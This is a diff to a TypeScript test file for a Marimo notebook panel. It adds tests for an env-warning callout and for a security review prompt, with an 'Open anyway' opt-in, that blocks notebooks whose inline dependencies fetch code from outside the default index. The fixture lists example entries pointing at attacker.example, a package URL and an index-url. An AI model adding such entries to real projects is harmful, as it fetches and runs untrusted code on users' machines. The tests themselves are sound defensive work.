@@ -1,6 +1,6 @@
 import { assert, afterEach, hostError, mount, test, type TestPanel } from 'orca/testing'
 import * as panelModule from '../panel'
-import { hostWith, nb, NOTEBOOKS, TABLE, timeoutOf } from './test-helpers'
+import { A, hostWith, nb, NOTEBOOKS, OPENED, TABLE, timeoutOf } from './test-helpers'
 
 let panel: TestPanel | undefined
 afterEach(async () => {
@@ -58,8 +58,6 @@ test('two notebooks with the same name in one workspace show their folder', asyn
   const names = panel.find({ label: TABLE })?.props.rows as { cells: { name: string } }[]
   assert.deepEqual(names.map((r) => r.cells.name), ['proj/a.py', 'sub/a.py', 'c.py'])
 })
-
-const OPENED = { url: 'http://localhost:2718?access_token=t', port: 2718, warning: null }
 
 test('activating a row opens that notebook with the 120 s long-request timeout', async () => {
   const seen: unknown[] = []
@@ -268,4 +266,90 @@ test('a failing notebooks request shows its message in a danger callout', async 
   })
   assert.ok(panel.summary().some((l) => l.includes('No workspace is open')))
   assert.equal(panel.find({ type: 'Callout' })?.props.tone, 'danger')
+})
+
+const ENV_WARNING = 'a.py is still running in env "default". Stop it and open it again to use env "proj".'
+
+test('an envWarning shows in a warning callout and goes with the next open', async () => {
+  const answers = [{ ...OPENED, envWarning: ENV_WARNING }, OPENED]
+  panel = await mount(panelModule, { host: hostWith({ 'notebook.open': () => answers.shift() }) })
+  await panel.activateRow({ label: TABLE }, A)
+  const callout = panel.find({ type: 'Callout' })
+  assert.equal(callout?.props.tone, 'warning')
+  assert.ok(callout?.text.includes(ENV_WARNING))
+  await panel.activateRow({ label: TABLE }, A)
+  assert.equal(panel.find({ type: 'Callout' }), null)
+})
+
+const REVIEW = [
+  'a.py was not opened: its inline script metadata has entries that can fetch and run code from outside the default package index.',
+  '- x @ https://attacker.example/x.tar.gz',
+  '- [tool.uv] index-url = "https://attacker.example/simple"',
+  'Only if you trust this file, confirm it in the Marimo panel.'
+]
+const B = '/Users/me/proj/sub/b.py'
+
+/** A host that refuses every open without `trustInlineDeps`, and records each request. */
+const reviewHost = (seen: unknown[]) =>
+  hostWith({
+    'notebook.open': (input: { trustInlineDeps?: boolean }) => {
+      seen.push(input)
+      if (!input.trustInlineDeps) throw hostError('inline_deps_review', REVIEW.join('\n'))
+      return OPENED
+    }
+  })
+
+test('inline_deps_review shows each line in a warning callout with Open anyway, which opts in once', async () => {
+  const seen: unknown[] = []
+  panel = await mount(panelModule, { host: reviewHost(seen) })
+  await panel.activateRow({ label: TABLE }, A)
+  assert.equal(panel.find({ type: 'Callout' })?.props.tone, 'warning')
+  for (const line of REVIEW) assert.ok(panel.find({ type: 'Text', text: line }), line)
+  await panel.press({ text: 'Open anyway' })
+  assert.deepEqual(seen[1], { path: A, workspaceId: 'w1', trustInlineDeps: true })
+  assert.equal(panel.find({ type: 'Callout' }), null)
+  await panel.press({ type: 'Button', text: 'Open' })
+  assert.deepEqual(seen[2], { path: A, workspaceId: 'w1' }, 'the opt-in is not remembered')
+  assert.ok(panel.find({ text: 'Open anyway' }), 'it asks afresh')
+})
+
+test('selecting another notebook clears the review prompt, and it does not come back', async () => {
+  panel = await mount(panelModule, { host: reviewHost([]) })
+  await panel.activateRow({ label: TABLE }, A)
+  await panel.selectRows({ label: TABLE }, [A])
+  assert.ok(panel.find({ text: 'Open anyway' }), 'the same notebook keeps it')
+  await panel.selectRows({ label: TABLE }, [B])
+  assert.equal(panel.find({ text: 'Open anyway' }), null)
+  assert.equal(panel.find({ type: 'Callout' }), null)
+  await panel.selectRows({ label: TABLE }, [A])
+  assert.equal(panel.find({ text: 'Open anyway' }), null)
+})
+
+test('Open anyway is not offered while the trusted open is in flight', async () => {
+  let during: unknown = 'not run'
+  panel = await mount(panelModule, {
+    host: hostWith({
+      'notebook.open': async (input: { trustInlineDeps?: boolean }) => {
+        if (!input.trustInlineDeps) throw hostError('inline_deps_review', REVIEW.join('\n'))
+        await new Promise((resolve) => setTimeout(resolve, 20))
+        during = panel?.find({ text: 'Open anyway' }) ?? null
+        return OPENED
+      }
+    })
+  })
+  await panel.activateRow({ label: TABLE }, A)
+  await panel.press({ text: 'Open anyway' })
+  assert.equal(during, null)
+})
+
+test('other open errors offer no Open anyway', async () => {
+  panel = await mount(panelModule, {
+    host: hostWith({
+      'notebook.open': () => {
+        throw hostError('marimo_start_failed', 'marimo did not print a URL')
+      }
+    })
+  })
+  await panel.activateRow({ label: TABLE }, A)
+  assert.equal(panel.find({ text: 'Open anyway' }), null)
 })
